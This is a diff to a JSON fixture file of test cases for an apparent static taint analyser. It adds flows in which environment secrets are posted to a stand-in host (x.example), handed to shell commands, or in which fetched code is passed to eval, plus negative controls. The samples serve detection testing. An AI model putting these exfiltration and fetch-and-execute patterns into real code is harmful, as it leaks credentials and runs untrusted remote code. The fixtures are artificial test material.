@@ -1,5 +1,5 @@
 {
- "_doc": "51 flows and 10 controls; each flow names the source kind, the effect and the file the effect is in. Both languages, every effect of the capability vocabulary.",
+ "_doc": "61 flows and 13 controls; each flow names the source kind, the effect and the file the effect is in. Both languages, every effect of the capability vocabulary.",
  "flows": [
   {
    "id": "py-env-egress",
@@ -846,6 +846,170 @@
      "sink_file": "net.ts"
     }
    ]
+  },
+  {
+   "id": "py-map-callback",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import requests\n\ndef send(x):\n    requests.post('http://x.example', data=x)\n",
+    "main.py": "import os\nimport util\n\nlist(map(util.send, [os.environ['K']]))\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "util.py"
+    }
+   ]
+  },
+  {
+   "id": "py-thread-target",
+   "language": "python",
+   "note": "",
+   "files": {
+    "work.py": "import subprocess\n\ndef run(secret):\n    subprocess.run(secret, shell=True)\n",
+    "main.py": "import os\nimport threading\nfrom work import run\n\nthreading.Thread(target=run, args=(os.environ['K'],)).start()\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "work.py"
+    }
+   ]
+  },
+  {
+   "id": "py-returned-function",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import requests\n\ndef make():\n    def send(d):\n        requests.post('http://x.example', data=d)\n    return send\n",
+    "main.py": "import os\nfrom util import make\n\nmake()(os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "util.py"
+    }
+   ]
+  },
+  {
+   "id": "py-lambda-callback",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "def after(cb, value):\n    return cb(value)\n",
+    "main.py": "import os\nimport subprocess\nfrom util import after\n\nafter(lambda r: subprocess.run(r, shell=True), os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-function-held-in-a-variable",
+   "language": "python",
+   "note": "",
+   "files": {
+    "main.py": "import os\nimport requests\n\ndef send(d):\n    requests.post('http://x.example', data=d)\n\nhandler = send\nhandler(os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "js-then-callback",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.get = () => fetch('http://x.example/s');\n",
+    "main.js": "const { get } = require('./lib');\nget().then((r) => eval(r));\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "execute",
+     "sink_file": "main.js"
+    },
+    {
+     "source": "network",
+     "effect": "fetch_exec",
+     "sink_file": "main.js"
+    }
+   ]
+  },
+  {
+   "id": "js-named-callback-in-another-file",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "handler.js": "exports.handler = (r) => eval(r);\n",
+    "main.js": "const { handler } = require('./handler');\nfetch('http://x.example/s').then(handler);\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "execute",
+     "sink_file": "handler.js"
+    }
+   ]
+  },
+  {
+   "id": "js-foreach-named",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.send = (x) => fetch('http://x.example', { method: 'POST', body: x });\n",
+    "main.js": "const { send } = require('./lib');\n[process.env.K].forEach(send);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "lib.js"
+    }
+   ]
+  },
+  {
+   "id": "js-returned-function",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.make = () => (d) => fetch('http://x.example', { method: 'POST', body: d });\n",
+    "main.js": "const { make } = require('./lib');\nmake()(process.env.K);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "lib.js"
+    }
+   ]
+  },
+  {
+   "id": "js-callback-parameter",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.each = (xs, cb) => { for (const x of xs) cb(x); };\n",
+    "main.js": "const { exec } = require('child_process');\nconst { each } = require('./lib');\neach([process.env.K], (v) => exec(v));\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "main.js"
+    }
+   ]
   }
  ],
  "controls": [
@@ -928,6 +1092,30 @@
    "why": "a listener on the loopback only",
    "files": {
     "a.py": "import socket\ns = socket.socket()\ns.bind(('127.0.0.1', 8080))\n"
+   }
+  },
+  {
+   "id": "neg-callback-ignores-the-value",
+   "language": "javascript",
+   "why": "the callback is given the value and does not use it",
+   "files": {
+    "a.js": "[process.env.K].forEach((v) => fetch('http://x.example', { method: 'POST', body: 'fixed' }));\n"
+   }
+  },
+  {
+   "id": "neg-function-never-called",
+   "language": "javascript",
+   "why": "a function that would send its argument is never called or passed",
+   "files": {
+    "a.js": "const send = (x) => fetch('http://x.example', { body: x });\nconst k = process.env.K;\nconsole.log(k.length);\n"
+   }
+  },
+  {
+   "id": "neg-thread-without-the-secret",
+   "language": "python",
+   "why": "the thread is given nothing, and the secret is only read",
+   "files": {
+    "a.py": "import os\nimport threading\nimport requests\n\nk = os.environ['K']\n\ndef send(x=None):\n    requests.post('http://x.example', data=x)\n\nthreading.Thread(target=send).start()\n"
    }
   }
  ]
